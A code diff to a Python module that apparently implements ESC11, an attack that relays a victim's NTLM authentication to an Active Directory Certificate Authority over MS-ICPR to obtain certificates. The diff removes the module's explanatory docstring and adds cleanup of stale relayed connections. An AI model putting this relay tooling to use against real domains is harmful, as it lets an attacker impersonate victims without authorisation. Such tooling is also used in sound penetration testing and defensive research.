@@ -1,16 +1,3 @@
-"""Certificate enrollment over a relayed NTLM authentication to MS-ICPR over RPC (ESC11).
-
-A DCE/RPC connection is authenticated by its bind: the victim's NTLM NEGOTIATE travels in
-the bind, the CA's CHALLENGE comes back in the bind acknowledgement, and the victim's
-AUTHENTICATE completes it in an AUTH3. The relay holds no session key, so it can neither
-sign nor seal, and the connection is bound at the connect authentication level. A CA that
-enforces packet privacy on ICertPassage (IF_ENFORCEENCRYPTICERTREQUEST) refuses such a
-request, which is exactly the setting ESC11 is about.
-
-The private key never reaches this module: the caller supplies a PKCS#10 request and
-receives the issued certificate.
-"""
-
 from __future__ import annotations
 
 from contextlib import suppress
@@ -151,6 +138,10 @@ class IcprEnrollment:
     def challenge(self, negotiate_message: bytes) -> bytes:
         """Forward the victim's NTLM NEGOTIATE and return the CA's CHALLENGE."""
         binding = self._binding or self.negotiate()
+        # A victim that restarts the handshake is challenged again; drop the previous
+        # relayed bind before opening the new one so the connection is not leaked.
+        _disconnect(self._dce)
+        self._dce = None
         try:
             self._dce = _connect(binding, relayed=True)
             return bytes(self._dce.bind_relayed(icpr.MSRPC_UUID_ICPR, negotiate_message))
